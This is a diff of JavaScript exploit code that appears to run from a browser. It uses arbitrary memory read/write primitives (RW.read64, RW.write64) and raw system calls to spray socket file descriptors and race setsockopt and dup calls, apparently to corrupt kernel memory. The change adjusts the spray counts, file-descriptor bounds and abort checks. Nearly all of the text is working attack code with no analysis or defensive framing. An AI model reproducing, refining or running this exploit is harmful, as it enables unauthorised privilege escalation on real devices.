@@ -1389,23 +1389,23 @@ function run(){
                     var last=127n;
                     plog("X1408S-PREFILL","skip bound=128 n=0 last=127");
                     var fillLast=0n, fillAdd=0, fillAbort=false;
-                    for(var ff=0; ff<80 && sprayCalls.length<115; ff++){
+                    for(var ff=0; ff<80; ff++){
                       doSys(97,28n,2n,0n,0n,0n,pg398++);
                       var fsfd=RW.read64(SCR);
                       if(!(fsfd>=0n && fsfd<0x1000n)){ fillAbort=true; break; }
-                      if(fsfd>=192n){ fillAbort=true; break; }
+                      if(fsfd>=128n){ fillAbort=true; break; }
                       sprayFds.push(fsfd); sprayCalls.push({num:105,args:[fsfd,41n,51n,RBUF,2040n]});
                       fillAdd++; fillLast=fsfd;
+                      if(fsfd>=127n) break;
                     }
-                    plog("X1408S-FILL","added="+fillAdd+" last=0x"+fillLast.toString(16)+" n="+sprayCalls.length);
-                    if(fillAbort || sprayCalls.length<115){ plog("X1408S-ABORT","fill last=0x"+fillLast.toString(16)+" n="+sprayCalls.length+" need=115"); return; }
+                    if(fillAbort || sprayCalls.length<48){ plog("X1408S-ABORT","fill last=0x"+fillLast.toString(16)+" n="+sprayCalls.length); return; }
                     var delayC=0;
                     var preCalls=sprayCalls.slice(0,1);
                     var raceCalls=[];
-                    for(var dm=1; dm<18; dm++) raceCalls.push(sprayCalls[dm]);
+                    for(var dm=1; dm<18 && dm<sprayCalls.length; dm++) raceCalls.push(sprayCalls[dm]);
                     for(var sc=0; sc<0; sc++) raceCalls.push({num:41,args:[fd398]});
                     raceCalls.push({num:41,args:[fd398],save:rig2.F+0x08n});
-                    for(var sw=18; sw<115; sw++) raceCalls.push(sprayCalls[sw]);
+                    for(var sw=18; sw<115 && sw<sprayCalls.length; sw++) raceCalls.push(sprayCalls[sw]);
                     var TS=PAD+0xf00n;
                     RW.write64(TS,0n); RW.write64(TS+8n,1000000n);
                     var postCalls=[];
